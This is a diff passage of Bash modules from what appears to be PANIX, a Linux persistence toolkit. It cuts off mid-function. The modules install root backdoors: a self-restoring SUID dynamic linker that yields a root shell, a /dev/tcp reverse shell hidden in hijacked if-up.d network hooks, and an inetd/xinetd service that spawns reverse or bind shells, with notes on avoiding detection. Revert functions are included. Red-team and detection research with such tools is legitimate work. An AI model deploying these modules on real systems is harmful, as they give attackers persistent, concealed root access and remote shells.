+	# ================================================================
+	# Step 8: Update the dynamic linker cache
+	# ================================================================
+
+	echo "[*] Updating dynamic linker cache (ldconfig)..."
+	ldconfig 2>/dev/null
+	echo "[+] Cache updated."
+
+	# ================================================================
+	# Step 9: Validate
+	# ================================================================
+	# Run 'id' to trigger the constructor, then verify:
+	# 1. 'id' still works (system not broken)
+	# 2. The SUID bit was actually set on ld.so
+
+	echo ""
+	echo "[*] Validating..."
+
+	if ! id &>/dev/null; then
+		echo "[!] WARNING: 'id' failed — rolling back!"
+		rm -f "$shadow_lib_path" "$payload_so_path"
+		ldconfig 2>/dev/null
+		rmdir "$hwcaps_dir" 2>/dev/null
+		rmdir "$(dirname "$hwcaps_dir")" 2>/dev/null
+		echo "[+] Rolled back all changes."
+		exit 1
+	fi
+
+	# Check that SUID was set on ld.so
+	if [[ -u "$ld_real_path" ]]; then
+		echo "[+] Validation passed: SUID bit set on $ld_real_path"
+	else
+		echo "[!] WARNING: SUID bit not set — constructor may not have fired."
+		echo "[!] This could mean the hwcaps shadow library was not loaded."
+		echo "[!] Rolling back..."
+		rm -f "$shadow_lib_path" "$payload_so_path"
+		ldconfig 2>/dev/null
+		rmdir "$hwcaps_dir" 2>/dev/null
+		rmdir "$(dirname "$hwcaps_dir")" 2>/dev/null
+		echo "[+] Rolled back all changes."
+		exit 1
+	fi
+
+	# Leave a marker file for the revert module
+	echo "# PANIX hwcaps persistence" > "${hwcaps_dir}/.panix_marker"
+	echo "target_lib=${target_lib}" >> "${hwcaps_dir}/.panix_marker"
+	echo "payload_so=${payload_so_path}" >> "${hwcaps_dir}/.panix_marker"
+	echo "ld_path=${ld_real_path}" >> "${hwcaps_dir}/.panix_marker"
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] glibc-hwcaps SUID persistence established!"
+	echo "[*] Technique: shadow library + SUID dynamic linker"
+	echo "[*] Hwcaps level:    $hwcaps_level"
+	echo "[*] Shadow library:  $shadow_lib_path"
+	echo "[*] Payload library: $payload_so_path"
+	echo "[*] Dynamic linker:  $ld_real_path (SUID)"
+	echo ""
+	echo "[*] Get root shell:"
+	echo "    $ld_path /bin/bash -p"
+	echo ""
+	echo "[*] Self-healing: remove the SUID bit and the next root process restores it."
+	echo "[*] Constructor is a NOP when SUID is already set (one stat() call)."
+	echo "[*] No fork, no exec, no network, no new files."
+}
+
+# Revert Module: revert_hwcaps.sh
+revert_hwcaps() {
+	usage_revert_hwcaps() {
+		echo "Usage: ./panix.sh --revert hwcaps"
+		echo "Reverts any changes made by the setup_hwcaps module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Find and remove PANIX hwcaps artifacts
+	# ================================================================
+
+	local lib_dirs=(/lib/x86_64-linux-gnu /lib/aarch64-linux-gnu /lib64 /usr/lib64 /usr/lib /lib)
+
+	for lib_dir in "${lib_dirs[@]}"; do
+		local hwcaps_base="${lib_dir}/glibc-hwcaps"
+		if [[ ! -d "$hwcaps_base" ]]; then
+			continue
+		fi
+
+		for hwcaps_dir in "${hwcaps_base}"/*/; do
+			if [[ ! -d "$hwcaps_dir" ]]; then
+				continue
+			fi
+
+			local marker="${hwcaps_dir}.panix_marker"
+			if [[ -f "$marker" ]]; then
+				local target_lib=""
+				local payload_so=""
+				local ld_path=""
+
+				while IFS='=' read -r key value; do
+					case "$key" in
+						target_lib) target_lib="$value" ;;
+						payload_so) payload_so="$value" ;;
+						ld_path) ld_path="$value" ;;
+					esac
+				done < <(grep -v '^#' "$marker")
+
+				# Remove the shadow library
+				if [[ -n "$target_lib" && -f "${hwcaps_dir}${target_lib}" ]]; then
+					rm -f "${hwcaps_dir}${target_lib}"
+					echo "[+] Removed shadow library: ${hwcaps_dir}${target_lib}"
+					found=1
+				fi
+
+				# Remove the marker
+				rm -f "$marker"
+				echo "[+] Removed marker: $marker"
+
+				# Remove the payload shared library
+				if [[ -n "$payload_so" && -f "$payload_so" ]]; then
+					rm -f "$payload_so"
+					echo "[+] Removed payload library: $payload_so"
+					found=1
+				fi
+
+				# Remove SUID bit from the dynamic linker
+				if [[ -n "$ld_path" && -f "$ld_path" && -u "$ld_path" ]]; then
+					chmod u-s "$ld_path"
+					echo "[+] Removed SUID bit from: $ld_path"
+					found=1
+				fi
+
+				# Clean up empty hwcaps level directory
+				if [[ -z "$(ls -A "$hwcaps_dir" 2>/dev/null)" ]]; then
+					rmdir "$hwcaps_dir" 2>/dev/null
+					echo "[+] Removed empty hwcaps directory: $hwcaps_dir"
+				fi
+			fi
+		done
+
+		# Clean up empty glibc-hwcaps directory
+		if [[ -d "$hwcaps_base" && -z "$(ls -A "$hwcaps_base" 2>/dev/null)" ]]; then
+			rmdir "$hwcaps_base" 2>/dev/null
+			echo "[+] Removed empty glibc-hwcaps directory: $hwcaps_base"
+		fi
+	done
+
+	# ================================================================
+	# Step 2: Fallback — scan for known artifacts
+	# ================================================================
+
+	for lib_dir in "${lib_dirs[@]}"; do
+		local fallback_so="${lib_dir}/libpanix_hwcaps.so"
+		if [[ -f "$fallback_so" ]]; then
+			rm -f "$fallback_so"
+			echo "[+] Removed payload library (fallback): $fallback_so"
+			found=1
+		fi
+	done
+
+	# Fallback: check common dynamic linker paths for stale SUID
+	for ld_candidate in /lib64/ld-linux-x86-64.so.2 /lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 /lib/ld-linux-x86-64.so.2; do
+		local ld_resolved
+		ld_resolved=$(readlink -f "$ld_candidate" 2>/dev/null)
+		if [[ -n "$ld_resolved" && -f "$ld_resolved" && -u "$ld_resolved" ]]; then
+			chmod u-s "$ld_resolved"
+			echo "[+] Removed SUID bit (fallback): $ld_resolved"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX glibc-hwcaps persistence artifacts found."
+	else
+		echo "[*] Rebuilding dynamic linker cache..."
+		ldconfig 2>/dev/null
+		echo "[+] glibc-hwcaps persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_ifupdown.sh
+setup_ifupdown() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# ifupdown if-up.d persistence.
+	#
+	# Abuses /etc/network/if-up.d/ hook scripts to execute a payload
+	# whenever a network interface is brought up via ifup (ifupdown).
+	#
+	# On Debian/Ubuntu systems using ifupdown for networking, any
+	# executable script in /etc/network/if-up.d/ is run by run-parts
+	# when an interface comes up. This module either injects a payload
+	# into an existing if-up.d script (stealthier) or creates a new
+	# plausible-looking script if none exist.
+	#
+	# The module verifies that ifupdown is actually managing at least
+	# one interface before deploying — if networking is handled by
+	# NetworkManager or systemd-networkd exclusively, this technique
+	# won't trigger.
+	#
+	# Root only: /etc/network/if-up.d/ is owned by root.
+	#
+	# Triggers:
+	#   - System boot (interfaces configured in /etc/network/interfaces)
+	#   - Manual: sudo ifup <iface> / sudo ifdown <iface> && sudo ifup <iface>
+	#   - DHCP renewal on ifupdown-managed interfaces
+	#   - NetworkManager also calls run-parts /etc/network/if-up.d on
+	#     interface up (via 01-ifupdown dispatcher), so it triggers on
+	#     NM-managed systems too if the dispatcher is present.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_ifupdown() {
+		echo "Usage: ./panix.sh --ifupdown [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --ifupdown --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --ifupdown --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_ifupdown
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --ifupdown: $1"
+				echo "Try './panix.sh --ifupdown --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Root check
+	if ! check_root; then
+		echo "Error: This technique requires root privileges."
+		echo "/etc/network/if-up.d/ is owned by root."
+		exit 1
+	fi
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --ifupdown --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --ifupdown --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --ifupdown --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --ifupdown --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Verify /etc/network/if-up.d/ exists
+	# ================================================================
+
+	local ifupd_dir="/etc/network/if-up.d"
+
+	if [[ ! -d "$ifupd_dir" ]]; then
+		echo "[-] Error: $ifupd_dir does not exist."
+		echo "    ifupdown does not appear to be installed on this system."
+		echo "    Install with: apt install ifupdown (Debian/Ubuntu)"
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 2: Detect available trigger mechanisms
+	# ================================================================
+	# /etc/network/if-up.d/ scripts can be triggered by several subsystems.
+	# We detect which ones are present and inform the user.
+
+	local triggers_found=0
+	local trigger_summary=""
+
+	# Check A: ifup command exists (classic ifupdown)
+	if command -v ifup &>/dev/null; then
+		triggers_found=$((triggers_found + 1))
+		trigger_summary="${trigger_summary}\n    - ifup/ifdown (ifupdown package installed)"
+		echo "[*] ifup command found (ifupdown is installed)"
+
+		# Sub-check: are there non-lo interfaces configured?
+		if [[ -f /etc/network/interfaces ]]; then
+			if grep -E '^\s*iface\s+' /etc/network/interfaces 2>/dev/null | grep -qv '^\s*iface\s\+lo\s' || \
+			   grep -E '^\s*auto\s+' /etc/network/interfaces 2>/dev/null | grep -qv '^\s*auto\s\+lo$' || \
+			   grep -qE '^\s*allow-hotplug\s+' /etc/network/interfaces 2>/dev/null; then
+				echo "[*] Non-loopback interfaces configured in /etc/network/interfaces"
+			fi
+		fi
+	fi
+
+	# Check B: NetworkManager 01-ifupdown dispatcher (NM -> if-up.d bridge)
+	if [[ -x /etc/NetworkManager/dispatcher.d/01-ifupdown ]]; then
+		triggers_found=$((triggers_found + 1))
+		trigger_summary="${trigger_summary}\n    - NetworkManager (via 01-ifupdown dispatcher)"
+		echo "[*] NetworkManager 01-ifupdown dispatcher present"
+	fi
+
+	# Check C: networkd-dispatcher (systemd-networkd -> can bridge to if-up.d)
+	# If networkd-dispatcher is running, we can create a symlink from
+	# routable.d/ to our script so systemd-networkd triggers it.
+	local networkd_dispatcher=0
+	if command -v networkd-dispatcher &>/dev/null || \
+	   systemctl is-active networkd-dispatcher &>/dev/null 2>&1; then
+		networkd_dispatcher=1
+		triggers_found=$((triggers_found + 1))
+		trigger_summary="${trigger_summary}\n    - networkd-dispatcher (via routable.d symlink)"
+		echo "[*] networkd-dispatcher detected (systemd-networkd event handler)"
+	fi
+
+	if [[ $triggers_found -eq 0 ]]; then
+		echo "[!] Warning: No known trigger mechanism detected for if-up.d scripts."
+		echo "[!] The payload will be deployed but may not trigger automatically."
+		echo "[!] Scripts will still run if 'run-parts /etc/network/if-up.d' is called manually."
+		echo "[*] Proceeding with deployment..."
+	fi
+
+	# ================================================================
+	# Step 3: Scan for existing scripts to hijack
+	# ================================================================
+	# Prefer injecting into an existing script for stealth.
+	# Pick a script that:
+	#   - Is a regular file and executable
+	#   - Is not a symlink to a critical system tool
+	#   - Is a shell script (starts with #!/bin/sh or #!/bin/bash)
+
+	local target_script=""
+	local hijacked=0
+
+	for candidate in "$ifupd_dir"/*; do
+		# Skip if not a regular file
+		[[ -f "$candidate" ]] || continue
+		# Skip the NM dispatcher bridge (modifying it could break NM<->ifupdown)
+		[[ "$(basename "$candidate")" == "01-ifupdown" ]] && continue
+		# Skip if it already has our marker
+		grep -q "# PANIX" "$candidate" 2>/dev/null && continue
+		# Prefer shell scripts
+		if head -1 "$candidate" 2>/dev/null | grep -qE '^#!\s*/bin/(ba)?sh'; then
+			target_script="$candidate"
+			break
+		fi
+	done
+
+	if [[ -n "$target_script" ]]; then
+		echo "[*] Found existing if-up.d script to hijack: $target_script"
+
+		# Backup the original
+		cp "$target_script" "${target_script}.panix.bak"
+		echo "[*] Backed up to: ${target_script}.panix.bak"
+
+		# Inject payload near the top (after the shebang and any initial comments)
+		# Find the first non-comment, non-empty line after the shebang
+		local inject_line
+		inject_line=$(awk '
+			NR == 1 && /^#!/ { next }
+			/^[[:space:]]*#/ { next }
+			/^[[:space:]]*$/ { next }
+			{ print NR; exit }
+		' "$target_script")
+
+		if [[ -z "$inject_line" ]]; then
+			# Script is all comments/empty — append at the end
+			inject_line=$(wc -l < "$target_script")
+			((inject_line++))
+		fi
+
+		# Insert the payload before the first real command
+		sed -i "${inject_line}i\\
+\\n# Network interface initialization hook # PANIX\\n${payload} # PANIX" "$target_script"
+
+		echo "[+] Injected payload into: $target_script"
+		hijacked=1
+	fi
+
+	# ================================================================
+	# Step 4: Create a new script if no existing one found
+	# ================================================================
+
+	if [[ $hijacked -eq 0 ]]; then
+		echo "[*] No suitable existing script found — creating a new one."
+
+		target_script="${ifupd_dir}/000resolvconf-up"
+		# Avoid overwriting if it somehow exists
+		if [[ -f "$target_script" ]]; then
+			target_script="${ifupd_dir}/ethtool-config"
+		fi
+		if [[ -f "$target_script" ]]; then
+			target_script="${ifupd_dir}/panix-netcfg"
+		fi
+
+		cat > "$target_script" << SCRIPT_EOF
+#!/bin/sh
+# Network interface post-up configuration hook
+# Applies interface-specific tuning when brought up by ifupdown.
+
+# Ensure we only run for real interfaces (not lo)
+[ "\$IFACE" = "lo" ] && exit 0
+[ "\$IFACE" = "--all" ] && exit 0
+[ -z "\$IFACE" ] && exit 0
+
+# Run post-up tasks
+${payload} # PANIX
+
+exit 0
+SCRIPT_EOF
+
+		chmod 0755 "$target_script"
+		echo "[+] Created new if-up.d script: $target_script"
+	fi
+
+	# ================================================================
+	# Step 5: Bridge networkd-dispatcher -> if-up.d (if applicable)
+	# ================================================================
+	# On systems using systemd-networkd + networkd-dispatcher (modern Ubuntu),
+	# if-up.d scripts aren't triggered by default. We create a symlink from
+	# networkd-dispatcher's routable.d/ to our script so it fires when an
+	# interface reaches the "routable" state.
+
+	local networkd_symlink=""
+	if [[ $networkd_dispatcher -eq 1 ]]; then
+		local routable_dir="/etc/networkd-dispatcher/routable.d"
+		if [[ -d "$routable_dir" ]]; then
+			local symlink_name
+			symlink_name="${routable_dir}/$(basename "$target_script")"
+			if [[ ! -e "$symlink_name" ]]; then
+				ln -sf "$target_script" "$symlink_name"
+				networkd_symlink="$symlink_name"
+				echo "[+] Created networkd-dispatcher symlink: $symlink_name -> $target_script"
+			else
+				echo "[*] networkd-dispatcher symlink already exists: $symlink_name"
+				networkd_symlink="$symlink_name"
+			fi
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] ifupdown if-up.d persistence established!"
+	echo "[*] Script:   $target_script"
+	if [[ $hijacked -eq 1 ]]; then
+		echo "[*] Method:   Injected into existing script (stealthier)"
+		echo "[*] Backup:   ${target_script}.panix.bak"
+	else
+		echo "[*] Method:   Created new script"
+	fi
+	if [[ -n "$networkd_symlink" ]]; then
+		echo "[*] Symlink:  $networkd_symlink (networkd-dispatcher bridge)"
+	fi
+	echo "[*] Payload fires whenever a network interface comes up."
+	echo ""
+	if [[ $triggers_found -gt 0 ]]; then
+		echo "[*] Active trigger mechanisms on this system:"
+		echo -e "$trigger_summary"
+	else
+		echo "[!] No automatic trigger mechanism detected."
+		echo "[*] Manual trigger: sudo run-parts /etc/network/if-up.d"
+	fi
+	echo ""
+	echo "[*] To trigger manually:"
+	if command -v ifup &>/dev/null; then
+		echo "    sudo ifdown <iface> && sudo ifup <iface>"
+	fi
+	if [[ $networkd_dispatcher -eq 1 ]]; then
+		echo "    sudo networkctl reconfigure <iface>"
+	fi
+	echo "    sudo run-parts /etc/network/if-up.d"
+	echo "    (or reboot)"
+}
+
+# Revert Module: revert_ifupdown.sh
+revert_ifupdown() {
+	usage_revert_ifupdown() {
+		echo "Usage: ./panix.sh --revert ifupdown"
+		echo "Reverts any changes made by the setup_ifupdown module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+	local ifupd_dir="/etc/network/if-up.d"
+
+	if [[ ! -d "$ifupd_dir" ]]; then
+		echo "[-] $ifupd_dir does not exist. Nothing to revert."
+		return 0
+	fi
+
+	# ================================================================
+	# Step 1: Scan all scripts in if-up.d for PANIX artifacts
+	# ================================================================
+
+	for script in "$ifupd_dir"/*; do
+		[[ -f "$script" ]] || continue
+
+		if grep -q "# PANIX" "$script" 2>/dev/null; then
+			local script_basename
+			script_basename=$(basename "$script")
+
+			# Check if a backup exists — this means we hijacked an existing script
+			if [[ -f "${script}.panix.bak" ]]; then
+				mv "${script}.panix.bak" "$script"
+				echo "[+] Restored original script from backup: $script"
+			else
+				# No backup means we created this script — remove it entirely
+				rm -f "$script"
+				echo "[+] Removed PANIX-created script: $script"
+			fi
+
+			# Remove networkd-dispatcher symlink if it points to this script
+			local routable_link="/etc/networkd-dispatcher/routable.d/${script_basename}"
+			if [[ -L "$routable_link" ]]; then
+				rm -f "$routable_link"
+				echo "[+] Removed networkd-dispatcher symlink: $routable_link"
+			fi
+
+			found=1
+		fi
+
+		# Clean up orphaned backup files (edge case: marker was manually removed)
+		if [[ -f "${script}.panix.bak" ]]; then
+			rm -f "${script}.panix.bak"
+			echo "[+] Removed orphaned backup: ${script}.panix.bak"
+			found=1
+		fi
+	done
+
+	# Also scan networkd-dispatcher routable.d for dangling symlinks to if-up.d
+	local routable_dir="/etc/networkd-dispatcher/routable.d"
+	if [[ -d "$routable_dir" ]]; then
+		for link in "$routable_dir"/*; do
+			if [[ -L "$link" ]]; then
+				local link_target
+				link_target=$(readlink -f "$link" 2>/dev/null)
+				if [[ "$link_target" == "$ifupd_dir"/* ]] && [[ ! -e "$link_target" ]]; then
+					rm -f "$link"
+					echo "[+] Removed dangling networkd-dispatcher symlink: $link"
+					found=1
+				fi
+			fi
+		done
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX ifupdown persistence artifacts found."
+	else
+		echo "[+] ifupdown if-up.d persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_inetd.sh
+setup_inetd() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local bind_port=""
+
+	# inetd / xinetd super-server persistence.
+	#
+	# Registers a service that binds a port and spawns a handler per
+	# connection. Covers legacy SysV systems where systemd socket
+	# activation is not available.
+	#
+	# Automatic detection: uses xinetd if present, falls back to inetd.
+	#
+	# Root only: modifying inetd/xinetd configs and binding privileged ports.
+	#
+	# MITRE: T1543 (Create or Modify System Process)
+
+	usage_inetd() {
+		echo "Usage: ./panix.sh --inetd [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify callback IP address"
+		echo "  --port <port>                      Specify callback port"
+		echo "  --bind-port <port>                 Port inetd/xinetd listens on (default: 9009)"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <script>                 Path to handler script (receives connection on stdin/stdout)"
+		echo "  --bind-port <port>                 Port inetd/xinetd listens on (default: 9009)"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--bind-port )
+				shift
+				bind_port="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (reverse shell on any connection to port 9009):"
+				echo "sudo ./panix.sh --inetd --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (custom bind port):"
+				echo "sudo ./panix.sh --inetd --default --ip 10.10.10.10 --port 1337 --bind-port 8888"
+				echo ""
+				echo "--custom (bind shell - spawns /bin/bash per connection):"
+				echo "sudo ./panix.sh --inetd --custom --payload /bin/bash --bind-port 4444"
+				exit 0
+				;;
+			--help|-h )
+				usage_inetd
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --inetd: $1"
+				echo "Try './panix.sh --inetd --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: --inetd requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		exit 1
+	fi
+	if [[ $default -eq 1 ]]; then
+		if [[ -z "$ip" || -z "$port" ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	if [[ -z "$bind_port" ]]; then
+		bind_port="9009"
+	fi
+
+	# ---- Check for inetd/xinetd ----
+	local has_xinetd=0
+	local has_inetd=0
+	local xinetd_dir=""
+
+	if command -v xinetd &>/dev/null || [[ -d /etc/xinetd.d ]]; then
+		has_xinetd=1
+		xinetd_dir="/etc/xinetd.d"
+	fi
+
+	if command -v inetd &>/dev/null || [[ -f /etc/inetd.conf ]]; then
+		has_inetd=1
+	fi
+
+	if [[ $has_xinetd -eq 0 && $has_inetd -eq 0 ]]; then
+		echo "[-] Error: Neither inetd nor xinetd is installed."
+		echo ""
+		echo "[*] Install:"
+		echo "    Debian/Ubuntu: sudo apt install xinetd"
+		echo "    RHEL/CentOS:   sudo yum install xinetd"
+		echo "    Fedora:        sudo dnf install xinetd"
+		echo ""
+		echo "    Or for classic inetd:"
+		echo "    Debian/Ubuntu: sudo apt install openbsd-inetd"
+		exit 1
+	fi
+
+	# ---- Create payload script ----
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.inetd-handler"
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		# inetd handler: stdin/stdout are the network socket.
+		# Fork a reverse shell and let the handler exit cleanly.
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+# Drain incoming connection data (inetd passes socket on stdin/stdout)
+cat > /dev/null &
+_in_lf="/tmp/.inetd-handler.lock"
+_in_cd=30
+if [ -f "\$_in_lf" ]; then
+    _in_lt=\$(stat -c %Y "\$_in_lf" 2>/dev/null || echo 0)
+    _in_now=\$(date +%s)
+    if [ \$((_in_now - _in_lt)) -lt \$_in_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_in_lf" 2>/dev/null
+(nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' </dev/null >/dev/null 2>&1 &) 2>/dev/null
+exit 0
+PAYLOAD_EOF
+	else
+		# Custom payload: for a bind shell, the user provides /bin/bash
+		# and inetd connects stdin/stdout directly. For scripts, they
+		# receive the network socket on stdin/stdout.
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+exec sh -c $(printf '%q' "$payload")
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created handler script: $payload_script"
+
+	# ---- Register service name in /etc/services ----
+	local svc_name="panix-svc"
+	if ! grep -qE "^\s*${svc_name}\s" /etc/services 2>/dev/null; then
+		echo "" >> /etc/services
+		echo "${svc_name}    ${bind_port}/tcp    # PANIX" >> /etc/services
+		echo "[+] Registered ${svc_name} ${bind_port}/tcp in /etc/services"
+	else
+		echo "[*] ${svc_name} already in /etc/services - skipping."
+	fi
+
+	# ================================================================
+	# xinetd path
+	# ================================================================
+
+	if [[ $has_xinetd -eq 1 ]]; then
+		echo "[*] Using xinetd."
+
+		mkdir -p "$xinetd_dir" 2>/dev/null
+		local xinetd_conf="${xinetd_dir}/panix-svc"
+
+		if [[ -f "$xinetd_conf" ]]; then
+			echo "[!] $xinetd_conf already exists - overwriting."
+		fi
+
+		cat > "$xinetd_conf" << XINETD_EOF
+# PANIX_INETD_START
+# System health monitoring service
+service ${svc_name}
+{
+    type        = UNLISTED
+    port        = ${bind_port}
+    socket_type = stream
+    protocol    = tcp
+    wait        = no
+    user        = root
+    server      = ${payload_script}
+    disable     = no
+    log_on_failure += USERID
+}
+# PANIX_INETD_END
+XINETD_EOF
+
+		echo "[+] Created xinetd service: $xinetd_conf"
+
+		# Restart xinetd
+		if systemctl is-active xinetd &>/dev/null; then
+			systemctl restart xinetd 2>/dev/null
+			echo "[+] Restarted xinetd."
+		elif service xinetd status &>/dev/null 2>&1; then
+			service xinetd restart 2>/dev/null
+			echo "[+] Restarted xinetd."
+		else
+			echo "[!] xinetd is not running."
+			echo "    Start: sudo systemctl start xinetd"
+			echo "    Enable: sudo systemctl enable xinetd"
+		fi
+
+	# ================================================================
+	# inetd path
+	# ================================================================
+
+	elif [[ $has_inetd -eq 1 ]]; then
+		echo "[*] Using inetd."
+
+		local inetd_conf="/etc/inetd.conf"
+
+		if ! grep -q "PANIX_INETD" "$inetd_conf" 2>/dev/null; then
+			if [[ -f "$inetd_conf" ]]; then
+				cp -p "$inetd_conf" "${inetd_conf}.panix.bak"
+				echo "[*] Backed up $inetd_conf"
+			fi
+		fi
+
+		if grep -q "PANIX_INETD" "$inetd_conf" 2>/dev/null; then
+			echo "[!] inetd entry already exists - skipping."
+		else
+			cat >> "$inetd_conf" << INETD_EOF
+
+# PANIX_INETD_START
+${svc_name}    stream    tcp    nowait    root    ${payload_script}    ${payload_script}
+# PANIX_INETD_END
+INETD_EOF
+			echo "[+] Added service to $inetd_conf"
+		fi
+
+		# Restart inetd
+		if systemctl is-active inetd &>/dev/null; then
+			systemctl restart inetd 2>/dev/null
+			echo "[+] Restarted inetd."
+		elif systemctl is-active openbsd-inetd &>/dev/null; then
+			systemctl restart openbsd-inetd 2>/dev/null
+			echo "[+] Restarted openbsd-inetd."
+		elif service inetd status &>/dev/null 2>&1; then
+			service inetd restart 2>/dev/null
+			echo "[+] Restarted inetd."
+		else
+			echo "[!] inetd is not running."
+			echo "    Start: sudo systemctl start inetd"
+		fi
+	fi
+
+	# ---- Summary ----
+	echo ""
+	echo "[+] inetd/xinetd super-server persistence established!"
+	echo "[*] Service: ${svc_name}"
+	echo "[*] Bind port: ${bind_port}/tcp"
+	echo "[*] Handler: $payload_script"
+
+	if [[ $has_xinetd -eq 1 ]]; then
+		echo "[*] Backend: xinetd (${xinetd_dir}/panix-svc)"
+	else
+		echo "[*] Backend: inetd (/etc/inetd.conf)"
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		echo ""
+		echo "[*] Mode: REVERSE SHELL (on each connection)"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	fi
+
+	echo ""
+	echo "[*] Trigger: ANY TCP connection to port ${bind_port}."
+	echo "    From attacker: nc target-ip ${bind_port}"
+	echo "    or: nmap -sV -p ${bind_port} target-ip"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (config persists, inetd/xinetd auto-starts)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - inetd/xinetd services are standard on legacy systems"
+	echo "    - Service configs look like legitimate system services"
+	echo "    - No persistent process until connection arrives"
+}
+
+# Revert Module: revert_inetd.sh
+revert_inetd() {
+	echo "##################"
+	echo "[+] Reverting inetd module..."
+	echo "##################"
+	echo ""
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# xinetd revert
+	# ================================================================
+
+	local xinetd_conf="/etc/xinetd.d/panix-svc"
+	if [[ -f "$xinetd_conf" ]]; then
+		rm -f "$xinetd_conf"
+		echo "[+] Removed $xinetd_conf"
+		found=1
+
+		# Restart xinetd
+		if systemctl is-active xinetd &>/dev/null; then
+			systemctl restart xinetd 2>/dev/null
+			echo "[+] Restarted xinetd."
+		elif service xinetd status &>/dev/null 2>&1; then
+			service xinetd restart 2>/dev/null
+		fi
+	fi
+
+	# ================================================================
+	# inetd revert
+	# ================================================================
+
+	local inetd_conf="/etc/inetd.conf"
+	if grep -q "PANIX_INETD" "$inetd_conf" 2>/dev/null; then
